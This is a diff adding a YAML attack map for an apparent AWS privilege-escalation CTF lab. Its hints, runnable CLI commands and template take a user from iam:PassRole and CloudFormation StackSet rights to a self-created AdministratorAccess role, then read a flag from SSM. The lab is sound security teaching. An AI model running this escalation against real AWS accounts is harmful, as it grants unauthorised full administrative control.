@@ -1,0 +1,122 @@
+attackMap:
+  nodes:
+    - id: starting-user
+      label: "Starting User"
+      type: principal
+      subType: iam-user
+      arn: "arn:aws:iam::{account_id}:user/pl-prod-cloudformation-003-to-admin-starting-user"
+      access:
+        type: assumed-breach-credentials
+      description: >
+        You have gained access to this principal's AWS IAM credentials. These could
+        have been obtained through many real-world vectors: phishing a developer and
+        gaining access to their workstation, compromising a browser session, exploiting
+        a vulnerable workload running in this AWS account, discovering credentials in
+        a public S3 bucket, or finding them hardcoded in source code or a CI/CD pipeline.
+
+        Regardless of how you obtained them, you are now operating as this principal.
+        This IAM user has iam:PassRole on the privileged execution role, cloudformation:CreateStackSet,
+        and cloudformation:CreateStackInstances permissions. These combined permissions allow you to
+        deploy a CloudFormation StackSet that creates IAM resources with any permissions you define.
+
+    - id: stackset
+      label: "CloudFormation StackSet"
+      type: resource
+      subType: cloudformation-stack
+      arn: "arn:aws:cloudformation:{region}:{account_id}:stackset/pl-prod-cloudformation-003-escalation-stackset:*"
+      description: >
+        A CloudFormation StackSet you create using the starting user's permissions. The StackSet is
+        configured to use the privileged execution role (passed via iam:PassRole) to perform resource
+        creation. When you deploy a stack instance from this StackSet, CloudFormation assumes the
+        execution role and creates the IAM resources defined in your template.
+
+    - id: escalated-role
+      label: "Escalated Admin Role"
+      type: principal
+      subType: iam-role
+      isAdmin: true
+      arn: "arn:aws:iam::{account_id}:role/pl-prod-cloudformation-003-to-admin-escalated-role"
+      description: >
+        An IAM role created by the CloudFormation StackSet using the privileged execution role's permissions.
+        The template you provided defines this role with AdministratorAccess and a trust policy allowing
+        the starting user to assume it. Once the stack instance completes successfully, you can assume
+        this role to gain full administrative access to the AWS account. Admin-equivalent credentials
+        are then used to read the scenario's CTF flag from SSM Parameter Store.
+
+    - id: ctf-flag
+      label: "CTF Flag"
+      type: resource
+      subType: ssm-parameter
+      isTarget: true
+      arn: "arn:aws:ssm:{region}:{account_id}:parameter/pathfinding-labs/flags/cloudformation-003-to-admin"
+      description: >
+        The CTF flag for this scenario, stored as an SSM parameter in the victim account.
+        Retrieving it requires administrator-equivalent permissions (ssm:GetParameter is
+        granted implicitly by AdministratorAccess). Your goal is to read this parameter
+        using the admin access gained by assuming the escalated role.
+
+  edges:
+    - from: starting-user
+      to: stackset
+      label: "iam:PassRole + cloudformation:CreateStackSet + cloudformation:CreateStackInstances"
+      description: >
+        Create a CloudFormation StackSet passing the privileged execution role, then deploy a stack
+        instance. CloudFormation assumes the execution role and creates the IAM resources defined in
+        the template, including the escalated admin role.
+      hints:
+        - "Create the StackSet with cloudformation:CreateStackSet, specifying the privileged execution role via --execution-role-name and passing the administration role via --administration-role-arn (iam:PassRole). Supply a template that creates an IAM role with AdministratorAccess trusted by your starting user. Include --capabilities CAPABILITY_NAMED_IAM."
+        - "Trigger resource creation with cloudformation:CreateStackInstances, then poll cloudformation:DescribeStackSetOperation until the status reaches SUCCEEDED. Wait 15 seconds after SUCCEEDED for IAM propagation before assuming the new role."
+        - "Browse to https://pathfinding.cloud/paths/cloudformation-003 for technique details."
+      commands:
+        - description: "Create a CloudFormation template defining an escalated admin role"
+          command: |
+            cat > /tmp/escalation-template.yaml << 'EOF'
+            AWSTemplateFormatVersion: '2010-09-09'
+            Resources:
+              EscalatedRole:
+                Type: AWS::IAM::Role
+                Properties:
+                  RoleName: pl-prod-cloudformation-003-to-admin-escalated-role
+                  AssumeRolePolicyDocument:
+                    Version: '2012-10-17'
+                    Statement:
+                      - Effect: Allow
+                        Principal:
+                          AWS: arn:aws:iam::ACCOUNT_ID:user/pl-prod-cloudformation-003-to-admin-starting-user
+                        Action: sts:AssumeRole
+                  ManagedPolicyArns:
+                    - arn:aws:iam::aws:policy/AdministratorAccess
+            EOF
+        - description: "Create the StackSet passing the privileged execution role"
+          command: "aws cloudformation create-stack-set --stack-set-name pl-prod-cloudformation-003-escalation-stackset --template-body file:///tmp/escalation-template.yaml --administration-role-arn arn:aws:iam::ACCOUNT_ID:role/pl-prod-cloudformation-003-to-admin-admin-role --execution-role-name pl-prod-cloudformation-003-to-admin-execution-role --capabilities CAPABILITY_NAMED_IAM"
+        - description: "Deploy a stack instance to create the escalated role"
+          command: "aws cloudformation create-stack-instances --stack-set-name pl-prod-cloudformation-003-escalation-stackset --accounts ACCOUNT_ID --regions us-east-1 --operation-preferences FailureToleranceCount=0,MaxConcurrentCount=1 --query 'OperationId' --output text"
+        - description: "Wait for the stack instance operation to complete"
+          command: "aws cloudformation describe-stack-set-operation --stack-set-name pl-prod-cloudformation-003-escalation-stackset --operation-id OPERATION_ID --query 'StackSetOperation.Status' --output text"
+
+    - from: stackset
+      to: escalated-role
+      label: "sts:AssumeRole"
+      description: >
+        Once the StackSet operation completes, assume the newly created escalated role to gain
+        full administrative access to the AWS account.
+      hints: []
+      commands:
+        - description: "Assume the escalated admin role"
+          command: "aws sts assume-role --role-arn arn:aws:iam::ACCOUNT_ID:role/pl-prod-cloudformation-003-to-admin-escalated-role --role-session-name escalation-session --query 'Credentials' --output json"
+        - description: "Verify administrative access"
+          command: "aws ssm get-parameter --name /pathfinding-labs/flags/cloudformation-003-to-admin --query 'Parameter.Value' --output text"
+
+    - from: escalated-role
+      to: ctf-flag
+      label: "Read CTF flag"
+      description: >
+        With administrative access gained by assuming the escalated role, retrieve the
+        scenario flag from SSM Parameter Store. AdministratorAccess grants ssm:GetParameter
+        on all parameters in the account, so no additional permissions are needed beyond
+        the admin credentials you now hold.
+      hints:
+        - "Use ssm:GetParameter with the parameter name /pathfinding-labs/flags/cloudformation-003-to-admin to retrieve the flag."
+      commands:
+        - description: "Retrieve the CTF flag from SSM Parameter Store"
+          command: "aws ssm get-parameter --name /pathfinding-labs/flags/cloudformation-003-to-admin --query 'Parameter.Value' --output text"
